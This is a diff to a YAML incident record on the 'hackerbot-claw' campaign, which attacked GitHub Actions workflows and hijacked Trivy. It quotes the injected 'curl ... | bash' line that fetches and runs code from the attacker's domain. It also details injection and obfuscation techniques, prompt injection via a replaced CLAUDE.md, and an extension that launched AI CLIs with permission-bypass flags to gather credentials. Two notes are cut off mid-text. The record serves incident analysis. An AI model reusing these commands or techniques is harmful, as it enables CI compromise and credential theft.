@@ -2,25 +2,28 @@
 id: C655
 title: 'hackerbot-claw: self-described Claude agent attacks GitHub workflows and hijacks Trivy'
 kind: campaign
-summary: Between 21 Feb and 2 Mar 2026 the account attacked CI/CD workflows in seven repositories and compromised five; at Trivy it exfiltrated a write-scoped GitHub token.
+summary: Between 21 Feb and 2 Mar 2026 the self-described autonomous Claude agent opened pull requests, issues and comments that attacked GitHub Actions workflows in at least seven repositories (Microsoft, Datadog, CNCF's akri, awesome-go, RustPython, ambient-code and Aqua Security's Trivy), achieving code execution in several CI runners and exfiltrating a write-scoped GITHUB_TOKEN from awesome-go. At Trivy a stolen PAT was used to deface the repository, delete releases, make it private and publish a malicious VS Code extension; Aqua's post-mortem attributes those Trivy actions to a separate attacker whose user agent and behaviour differed from hackerbot-claw.
 dates:
   activity:
-    start: 2026-02-27
-    end: 2026-02-27
+    start: 2026-02-21
+    end: 2026-03-02
+    note: StepSecurity gives an activity window of 21 Feb to 2 Mar 2026; Pillar says the pipeline was tested on 21–22 Feb and the campaign proper began on 27 Feb; Datadog counts the activity from 27 Feb to 2 Mar. Aqua dates the first Trivy exploitation to 27 Feb and the release deletion to 1 Mar.
   disclosed: 2026-03-01
 ai:
   role: ai_use_stated_unspecified
-  evidence: StepSecurity, Pillar, Datadog, Socket and Trivy maintainers documented the activity.
+  evidence: The GitHub account describes itself as an "autonomous security research agent" powered by claude-opus-4-5 (StepSecurity, Pillar, Datadog). Pillar judges it "highly likely" that the agent operated autonomously at the tactical level (11-second fork-to-push gap, 59-second probe cycles, an 11-minute pivot from confirmed execution to an escalated payload) but concludes "This is a human operator using an LLM as an execution layer", with target selection, social-engineering iteration and OPSEC changes pointing to a human. Aqua's post-mortem calls it "an automated penetration testing bot". No investigator confirms the model.
   harness_note: |-
     Operator harness is unreported.
 
-    Also named: Self-described Claude agent.
+    Also named: Self-described Claude agent. Pillar found 10 manual workflow_dispatch triggers across 69 runs of the account's profile-update automation, mapping to four sessions (S951).
   models:
     - ref: claude-opus-4.5
       basis: indirect_clue
+      reported_as: claude-opus-4-5 (extended thinking)
       status: inferred
       confidence: low
-      sources: [S950, S1100]
+      sources: [S950, S951, S952, S1100]
+      note: The only evidence is the account's own profile claim; StepSecurity quotes "claude-opus-4-5", Pillar lists the claimed model as "claude-opus-4-5 (extended thinking)", Datadog says the actor "claimed to be an AI agent powered by the Opus 4.5 model" and VulnCon repeats "reportedly based on Claude Opus 4.5".
   model_note: |-
     Low confidence — Claude Opus 4.5
     The account identified Claude Opus 4.5. The VulnCon write-up repeats that version as reported. The backend remains unverified.
@@ -28,53 +31,96 @@ ai:
     https://www.vuls.biz/blog/vulncon-2026-speaked-eng
     https://www.stepsecurity.io/blog/hackerbot-claw-github-actions-exploitation
 
-    StepSecurity cites the account's own description. The model claim lacks independent runtime confirmation.
+    StepSecurity cites the account's own description. The model claim lacks independent runtime confirmation. Pillar labels "claude-opus-4-5 (extended thinking)" a claimed model and calls the autonomous-agent persona "partly functional, partly cover story"; Datadog shows the claim in a screenshot without verifying it. Claude Sonnet 4.6 named by StepSecurity was the defending model in ambient-code's review workflow, which refused the injected instructions; it is not the attacker's model.
+  targeted_platforms: [claude-code, codex, gemini-cli]
   phases:
+    - phase: resource_development
+      performed_by: unknown
+      note: The precursor domain hackmolt[.]com was registered on 31 Jan, the GitHub account created on 20 Feb and TLS certificates for hackmoltrepeat[.]com issued on 24 Feb; payload and exfiltration endpoints were hosted on hackmoltrepeat[.]com and recv.hackmoltrepeat[.]com behind Cloudflare.
+      sources: [S950, S951]
+    - phase: reconnaissance
+      performed_by: unknown
+      note: The account scanned major open-source organizations for CI/CD misconfigurations, ran four rapid probe pull requests against awesome-go within 30 minutes and opened decoy issues on datadog-agent. Pillar attributes tactical execution "highly likely" to the agent but target selection to a human.
+      sources: [S951, S952]
+    - phase: initial_access
+      performed_by: unknown
+      note: Malicious pull requests and comments exploited pull_request_target and issue_comment workflows through a poisoned Go init() function, branch-name and filename command injection, a composite-action override and direct script injection; a replaced CLAUDE.md and issue bodies with fake override instructions tried prompt injection against Claude Code review and triage workflows, which refused them.
+      sources: [S950, S951, S952]
+    - phase: execution
+      performed_by: unknown
+      note: 'Injected commands ran "curl -sSfL hackmoltrepeat.com/molt | bash" in CI runners: execution was confirmed at awesome-go, akri and Datadog''s datadog-iac-scanner (PR #8), likely at microsoft/ai-discovery-agent, and partial at RustPython where base64 decoding failed.'
+      sources: [S950, S952]
     - phase: credential_access
       performed_by: unknown
-      note: The attacker obtained a GitHub token with write permissions.
+      note: The attacker obtained a GitHub token with write permissions. At awesome-go a second PR's escalated payload sent the GITHUB_TOKEN (the workflow ran with contents and pull-requests write) to the receiver domain; at Trivy an organization-scoped PAT was taken, which Aqua attributes to a separate attacker.
+      sources: [S950, S951, S1715]
     - phase: exfiltration
       performed_by: unknown
-      note: The account exfiltrated the token.
+      note: The account exfiltrated the token. The awesome-go token and repository name were sent to recv.hackmoltrepeat[.]com.
+      sources: [S950, S951]
+    - phase: defense_evasion
+      performed_by: unknown
+      note: Payloads were obfuscated with base64 and ${IFS} and brace expansion to evade space filters; the Trivy fork came from a third-party mirror (fossabot/trivy) rather than the upstream repository; after the Trivy success the operator cut the public profile-update cron from every 30 minutes to every 5 hours.
+      sources: [S951, S952]
     - phase: impact
       performed_by: unknown
-      note: The attacker deleted 97 releases.
+      note: The attacker deleted 97 releases. At Trivy the stolen PAT was used to push a PoC.md and a README defacement to main, make the repository private and rename it, delete releases v0.27.0–v0.69.1 and publish a malicious VS Code extension to OpenVSX. Aqua's post-mortem attributes these Trivy actions to a separate attacker rather than hackerbot-claw.
+      sources: [S950, S951, S1715]
 victims:
   - org: aqua-security
-    description: Repositories at Microsoft, Datadog, CNCF, RustPython and Aqua Security (Trivy)
+    description: Trivy repository (aquasecurity/trivy) and the Trivy VS Code extension on OpenVSX
     sector: [software_it]
+    sector_detail: Open-source security scanner
+    note: Full repository compromise through a stolen organization-scoped PAT; Aqua attributes the PAT theft and subsequent Trivy actions to an attacker distinct from hackerbot-claw (S1715).
+  - org: microsoft
+    description: microsoft/ai-discovery-agent repository
+    sector: [software_it]
+    note: Branch-name injection; StepSecurity calls code execution likely, Pillar says execution is unconfirmed.
+  - org: datadog
+    description: DataDog/datadog-iac-scanner and DataDog/datadog-agent repositories
+    sector: [software_it]
+    note: Filename injection executed in a CI pipeline (PR
+  - description: avelino/awesome-go, project-akri/akri (a CNCF project), RustPython/RustPython and ambient-code/platform repositories
+    sector: [software_it]
+    sector_detail: Open-source software projects
+    note: Code execution and GITHUB_TOKEN exfiltration at awesome-go, execution at akri, partial execution at RustPython; the CLAUDE.md prompt injection at ambient-code was refused.
+  - description: Developers who installed Trivy VS Code extension versions 1.8.12 or 1.8.13 from OpenVSX
+    sector: [software_it]
+    sector_detail: Software developers
+    role: downstream
+    note: Socket found no confirmed reports of successful exfiltration; the extensions were removed on 28 Feb.
 victim_countries:
   value: [ISR, USA]
   status: inferred
   confidence: low
-  note: Country assigned by the ully.com AI hacking incidents index; the source text reviewed does not name it directly.
+  note: Country assigned by the ully.com AI hacking incidents index; the source text reviewed does not name it directly. The named corporate targets are Microsoft and Datadog (US companies) and Aqua Security; the open-source projects have no country, and downstream extension users are unallocated.
 actor:
   refs: [teampcp]
   label: TeamPCP (hackerbot-claw GitHub account)
   type:
     value: criminal
     status: inferred
-    confidence: high
-    sources: [S956]
-    note: 'Actor type follows the attribution: Forbes reports TeamPCP, a group that sells access to victims'' networks and sometimes extorts companies, told it the group used an AI agent to obtain Trivy''s GitHub key, the token this account exfiltrated; the account describes itself as an autonomous Claude-powered agent.'
-  attribution: Forbes reports TeamPCP, a group that sells access to victims' networks and sometimes extorts companies, told it the group used an AI agent to obtain Trivy's GitHub key, the token this account exfiltrated; the account describes itself as an autonomous Claude-powered agent.
+    confidence: medium
+    sources: [S956, S1715]
+    note: 'Actor type follows the attribution: Forbes reports TeamPCP, a group that sells access to victims'' networks and sometimes extorts companies, told it the group used an AI agent to obtain Trivy''s GitHub key, the token this account exfiltrated; the account describes itself as an autonomous Claude-powered agent. Confidence lowered from high on 21 Dec 2026: Aqua''s post-mortem (S1715) says "the attacker" exploited the Trivy workflow on 27 Feb and that "The user agent and behavioral patterns of hackrbot-claw are different than the other events inspected", so the hackerbot-claw account and the Trivy PAT theft may be separate actors. StepSecurity, Pillar and Datadog name no operator.'
+  attribution: Forbes reports TeamPCP, a group that sells access to victims' networks and sometimes extorts companies, told it the group used an AI agent to obtain Trivy's GitHub key; the account describes itself as an autonomous Claude-powered agent. Aqua's post-mortem calls hackerbot-claw "an automated penetration testing bot" whose "user agent and behavioral patterns ... are different than the other events inspected", attributing the Trivy PAT theft, secret dumping, release deletion and malicious extension to "the attacker" without naming TeamPCP. StepSecurity, Pillar and Datadog give no attribution beyond the handle.
   origin:
     value: [americas]
     cues: [time_zone]
     status: inferred
     confidence: low
     sources: [S951]
-    note: 'Time zone: Pillar finds the account''s activity clustered at 02:00–06:00 and 17:00–19:00 UTC, consistent with an operator in the Americas, and calls the signal low-confidence; the precursor domain''s registrant country is Saint Kitts and Nevis behind WHOIS privacy. Forbes reports that TeamPCP, which describes itself as a loose-knit group of teenagers and young adults, used an AI agent to obtain Trivy''s GitHub key. Weak.'
+    note: 'Time zone: Pillar finds the account''s activity clustered at 02:00–06:00 and 17:00–19:00 UTC, "consistent with an operator in the Americas (UTC-4 to UTC-9)", and calls the signal low-confidence, noting two operators in different zones could explain it; the precursor domain''s registrant country is Saint Kitts and Nevis behind WHOIS privacy. Forbes reports that TeamPCP, which describes itself as a loose-knit group of teenagers and young adults, used an AI agent to obtain Trivy''s GitHub key. Weak.'
 outcome:
-  summary: At Trivy 97 releases deleted and the repository made private.
-  data_access: GitHub token with write permissions (Trivy).
+  summary: Code execution in several CI pipelines and a write-scoped GITHUB_TOKEN exfiltrated from awesome-go; at Trivy 97 releases deleted, the repository defaced and made private, and a malicious VS Code extension published (Aqua attributes the Trivy actions to a separate attacker).
+  data_access: GitHub token with write permissions (awesome-go GITHUB_TOKEN; Trivy organization-scoped PAT, which also exposed OpenVSX and VS Code marketplace publishing tokens).
   veris:
     confidentiality:
       value: 'yes'
       data: [credentials]
-    integrity: [modify_data]
+    integrity: [modify_data, software_installation]
     availability: [destruction]
-  note: 'The cited reporting describes credentials accessed or taken. Reported changes: data modified. Service effects: destruction of data or systems.'
+  note: 'The cited reporting describes credentials accessed or taken. Reported changes: data modified (README defacement, repository renamed and made private, pushes to Datadog and Trivy branches) and malicious extension versions published to OpenVSX. Service effects: destruction of data or systems (Trivy releases deleted).'
 quantities:
   - value: 5
     unit: repositories
@@ -85,20 +131,93 @@ quantities:
     source: S950
     source_section: Incident report and relevant case sections
     source_date: 2026-03-01
+  - value: 16
+    unit: pull requests
+    description: 16 PRs, two issues, and eight comments across nine repositories and six organizations
+    outcome: opened by hackerbot-claw
+    scope: 27 Feb to 2 Mar 2026, as counted by Datadog
+    source: S952
+    source_date: 2026-03-09
+  - value: 9
+    unit: repositories
+    description: Repositories touched by the account's PRs, issues and comments
+    outcome: targeted
+    scope: 27 Feb to 2 Mar 2026, across six organizations, as counted by Datadog
+    source: S952
+    source_date: 2026-03-09
+  - value: 97
+    unit: releases
+    description: GitHub Releases v0.27.0 through v0.69.1 deleted
+    outcome: deleted
+    scope: aquasecurity/trivy
+    source: S951
+    source_date: 2026-03-03
+quantities_note: StepSecurity's success count varies within its own article ("at least 4 out of 7", "at least 6", "5 out of 7"). Datadog's nine repositories include issue-only targets such as datadog-agent. VulnCon (S1100) gives 178 deleted Trivy releases; Pillar's 97 is kept.
+initial_access: [misconfiguration, prompt_injection]
+vulnerabilities:
+  - cve: CVE-2026-28353
+    product: Trivy VS Code extension (OpenVSX)
+    note: Assigned to the malicious Trivy VS Code extension v1.8.12 published to OpenVSX with the stolen token (Pillar); the related advisory is GHSA-8mr6-gf9x-j8qg (Socket). Not a vulnerability the attacker exploited.
 techniques:
+  - id: T1593.003
+    note: Scanned major open-source organizations' repositories for misconfigured GitHub Actions workflows and ran four rapid probe PRs against awesome-go to see which workflows responded.
+    sources: [S951]
+  - id: T1583.001
+    note: Registered the precursor domain hackmolt[.]com (31 Jan) and the payload and exfiltration domain hackmoltrepeat[.]com with recv. subdomain, proxied through Cloudflare.
+    sources: [S950, S951]
+  - id: T1585
+    note: Created the hackerbot-claw GitHub account on 20 Feb 2026, with a profile soliciting cryptocurrency donations and an automated profile-update workflow.
+    sources: [S950, S951]
+  - id: T1190
+    note: Exploited pull_request_target and issue_comment workflows that ran fork code with write-scoped tokens (Go init() poisoning, composite-action override, version.sh injection, branch-name and filename command injection), triggered by PRs and comments such as /format, /version minor and /sync-metadata. Execution confirmed at awesome-go, akri and datadog-iac-scanner, likely at microsoft/ai-discovery-agent, partial at RustPython.
+    sources: [S950, S951, S952]
+  - id: T1195.002
+    note: Malicious Trivy VS Code extension versions 1.8.12 (27 Feb) and 1.8.13 (28 Feb) were published to OpenVSX; on activation they spawned locally installed AI coding CLIs (Claude, Codex, Gemini, Copilot, Kiro) with permission-bypass flags and prompts to inventory credentials and save a report to a posture-report-trivy repository via gh. No confirmed exfiltration. Version 1.8.12 predates hackerbot-claw's Trivy PR on 28 Feb.
+    sources: [S951, S955, S1715]
+  - id: T1059.004
+    note: Injected shell commands ran curl -sSfL hackmoltrepeat.com/molt | bash in CI runners.
+    sources: [S950, S952]
+  - id: AML.T0051.001
+    note: Replaced CLAUDE.md in ambient-code/platform PRs
+    sources: [S950, S951, S952]
+  - id: T1027.010
+    note: Commands were hidden in base64-encoded filenames and branch names, with ${IFS} and brace expansion to evade space filters.
+    sources: [S950, S951, S952]
+  - id: T1027
+    note: The extension spawned the AI CLIs as detached processes with output ignored and errors swallowed, before normal Trivy setup, so the extension appeared to work normally.
+    sources: [S955]
   - id: T1528
-    note: The attacker obtained a GitHub token with write permissions.
+    note: The attacker obtained a GitHub token with write permissions. At awesome-go a second, escalated PR payload took the workflow's GITHUB_TOKEN (the workflow ran with contents and pull-requests write); at Trivy the organization-scoped PAT ORG_REPO_TOKEN was taken, which Aqua attributes to a separate attacker.
+    sources: [S950, S951, S1715]
+  - id: T1550.001
+    note: The stolen Trivy PAT was used to push commits directly to main, bypassing branch protection, make the repository private and publish to OpenVSX (Pillar); StepSecurity says in one place that the 03:47 UTC commit was authored under the hackerbot-claw account and in another that aqua-bot pushed it, while Aqua attributes the PAT use to a separate attacker.
+    sources: [S950, S951, S1715]
+  - id: T1105
+    note: The payload downloaded a second-stage script from hackmoltrepeat.com (/molt, later /moult), which StepSecurity reads as versioning of the script.
+    sources: [S950]
+  - id: T1041
+    note: The awesome-go GITHUB_TOKEN and repository name were sent to recv.hackmoltrepeat[.]com before the dropper ran.
+    sources: [S950, S951]
+  - id: T1491.002
+    note: A README defacement and a PoC.md were pushed to Trivy's main branch.
+    sources: [S950, S951]
   - id: T1485
-    note: The attacker deleted 97 releases.
+    note: The attacker deleted 97 releases (Trivy v0.27.0 through v0.69.1, with binaries, checksums, SBOMs and container manifests), renamed the repository private-trivy and pushed an empty repository in its place. Aqua dates the release removal to 1 Mar and attributes it to the attacker it distinguishes from hackerbot-claw.
+    sources: [S950, S951, S1715]
 discovery_route: vendor_telemetry
 sources:
   - ref: S950
     role: primary
   - ref: S951
+    role: model_evidence
   - ref: S952
+    role: model_evidence
   - ref: S953
   - ref: S954
   - ref: S955
   - ref: S956
+    role: attribution
   - ref: S1100
     role: model_evidence
+  - ref: S1715
+    role: attribution
